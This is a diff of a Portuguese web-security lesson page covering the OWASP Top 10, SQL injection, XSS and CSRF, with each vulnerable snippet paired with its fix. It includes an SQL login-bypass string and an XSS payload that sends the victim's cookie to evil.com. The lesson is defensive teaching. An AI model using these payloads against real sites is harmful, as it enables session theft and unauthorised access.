@@ -1,5 +1,11 @@
+<div class="bloco objetivos">
+  <p><strong>Ao final você consegue:</strong></p>
+  <ul><li>reconhecer SQL Injection, XSS e CSRF</li><li>dizer a correção de cada um</li><li>usar o OWASP Top 10 como mapa</li></ul>
+</div>
+
 <div class="card">
         <h3>7.1 Fundamentos Web — HTML, CSS, JavaScript</h3>
+        <p class="antes">Uma página de login com HTML, CSS e JavaScript. Observe como os dados saem do navegador; a validação de verdade tem de ser no servidor.</p>
         <pre data-lang="html"><code class="language-html">&lt;!DOCTYPE html&gt;
 &lt;html&gt;
 &lt;head&gt;
@@ -57,18 +63,18 @@
         <h3>7.2 OWASP TOP 10 (2025)</h3>
         <div class="table-wrap">
           <table>
-            <thead><tr><th>Rank</th><th>Vulnerabilidade</th><th>Descricao</th></tr></thead>
+            <thead><tr><th>Rank</th><th>Vulnerabilidade</th><th>Descrição</th></tr></thead>
             <tbody>
               <tr><td>A01</td><td>Broken Access Control</td><td>Acesso indevido a recursos restritos (inclui SSRF)</td></tr>
-              <tr><td>A02</td><td>Security Misconfiguration</td><td>Configuracoes inseguras</td></tr>
-              <tr><td>A03</td><td>Software Supply Chain Failures</td><td>Dependencias, build ou distribuicao comprometidos</td></tr>
-              <tr><td>A04</td><td>Cryptographic Failures</td><td>Falhas na protecao de dados sensiveis</td></tr>
+              <tr><td>A02</td><td>Security Misconfiguration</td><td>Configurações inseguras</td></tr>
+              <tr><td>A03</td><td>Software Supply Chain Failures</td><td>Dependências, build ou distribuição comprometidos</td></tr>
+              <tr><td>A04</td><td>Cryptographic Failures</td><td>Falhas na proteção de dados sensíveis</td></tr>
               <tr><td>A05</td><td>Injection</td><td>SQL, comandos do sistema, XSS</td></tr>
               <tr><td>A06</td><td>Insecure Design</td><td>Falhas de arquitetura</td></tr>
-              <tr><td>A07</td><td>Authentication Failures</td><td>Falhas em login e sessao</td></tr>
-              <tr><td>A08</td><td>Software or Data Integrity Failures</td><td>Codigo ou dados aceitos sem verificacao</td></tr>
+              <tr><td>A07</td><td>Authentication Failures</td><td>Falhas em login e sessão</td></tr>
+              <tr><td>A08</td><td>Software or Data Integrity Failures</td><td>Código ou dados aceitos sem verificação</td></tr>
               <tr><td>A09</td><td>Security Logging &amp; Alerting Failures</td><td>Falta de registro e de alerta</td></tr>
-              <tr><td>A10</td><td>Mishandling of Exceptional Conditions</td><td>Erros e situacoes anormais mal tratados</td></tr>
+              <tr><td>A10</td><td>Mishandling of Exceptional Conditions</td><td>Erros e situações anormais mal tratados</td></tr>
             </tbody>
           </table>
         </div>
@@ -76,36 +82,41 @@
 
 <div class="card">
         <h3>7.3 SQL Injection</h3>
-        <p><strong>Codigo VULNERAVEL:</strong></p>
-        <pre data-lang="python"><code class="language-python"># NUNCA FACA ISSO!
+        <p><strong>Código VULNERÁVEL:</strong></p>
+        <p class="antes">O jeito errado: o texto do usuário vira parte da consulta.</p>
+        <pre data-lang="python"><code class="language-python"># NUNCA FAÇA ISSO!
 cursor.execute(f"SELECT * FROM usuarios WHERE user='{usuario}' AND pass='{senha}'")</code></pre>
-        <p>Se o usuario digitar: <code>admin' OR '1'='1</code></p>
+        <p>Se o usuário digitar: <code>admin' OR '1'='1</code></p>
         <p>A query vira: <code>SELECT * FROM usuarios WHERE user='admin' OR '1'='1' AND pass='...'</code> → Login bypassado!</p>
-        <p><strong>Codigo SEGURO (Prepared Statements):</strong></p>
+        <p><strong>Código SEGURO (Prepared Statements):</strong></p>
+        <p class="antes">O jeito certo: a consulta e os valores vão separados.</p>
         <pre data-lang="python"><code class="language-python"># FORMA CORRETA
 cursor.execute("SELECT * FROM usuarios WHERE user=%s AND pass=%s", (usuario, senha))</code></pre>
       </div>
 
 <div class="card">
         <h3>7.4 XSS (Cross-Site Scripting)</h3>
-        <p><strong>Vulneravel:</strong></p>
-        <pre data-lang="html"><code class="language-html">&lt;!-- Entrada do usuario exibida diretamente --&gt;
+        <p><strong>Vulnerável:</strong></p>
+        <p class="antes">Uma página que imprime o que o usuário mandou, sem tratar. Observe onde um script entraria.</p>
+        <pre data-lang="html"><code class="language-html">&lt;!-- Entrada do usuário exibida diretamente --&gt;
 &lt;p&gt;Bem-vindo, &lt;?php echo $_GET['nome']; ?&gt;&lt;/p&gt;</code></pre>
         <p>Ataque: <code>?nome=&lt;script&gt;document.location='https://evil.com/steal?cookie='+document.cookie&lt;/script&gt;</code></p>
         <p><strong>Seguro:</strong></p>
+        <p class="antes">A correção: converter os caracteres especiais antes de mostrar.</p>
         <pre data-lang="python"><code class="language-python">import html
 nome_seguro = html.escape(nome_usuario)  # Converte &lt; para &amp;lt;, &gt; para &amp;gt;, etc.</code></pre>
       </div>
 
 <div class="card">
         <h3>7.5 CSRF (Cross-Site Request Forgery)</h3>
-        <p><strong>Protecao com Token:</strong></p>
+        <p><strong>Proteção com Token:</strong></p>
+        <p class="antes">Um token aleatório por sessão, conferido a cada formulário. Observe a comparação no servidor.</p>
         <pre data-lang="python"><code class="language-python">import secrets
 
 # Gerar token CSRF
 csrf_token = secrets.token_urlsafe(32)
 
-# No formulario HTML
+# No formulário HTML
 # &lt;input type="hidden" name="csrf_token" value="{{ csrf_token }}"&gt;
 
 # Verificar no servidor
@@ -120,3 +131,20 @@ def processar_requisicao(request):
 <div class="alert gold">
         <strong>Pratique de forma autorizada:</strong> a PortSwigger Web Security Academy oferece labs gratuitos de OWASP Top 10, XSS, SQLi e CSRF em ambiente legal e controlado.
       </div>
+
+<div class="bloco">
+  <h3>Exercícios</h3>
+  <p><strong>A.</strong> Explique com suas palavras por que a consulta preparada impede a injeção.</p>
+  <details><summary>Dica</summary><p>O que o banco trata como comando e o que trata como valor?</p></details>
+  <p><strong>B.</strong> Faça um laboratório de SQL Injection na PortSwigger Web Security Academy.</p>
+  <details><summary>Dica</summary><p>É um ambiente feito para isso.</p></details>
+</div>
+
+<div class="bloco">
+  <h3>Erros comuns</h3>
+  <ul>
+    <li><strong>Validar só no navegador.</strong> O atacante não precisa usar sua página.</li>
+    <li><strong>Tentar bloquear palavras como SELECT.</strong> Use consultas preparadas.</li>
+    <li><strong>Testar em site alheio.</strong> Só com autorização escrita.</li>
+  </ul>
+</div>
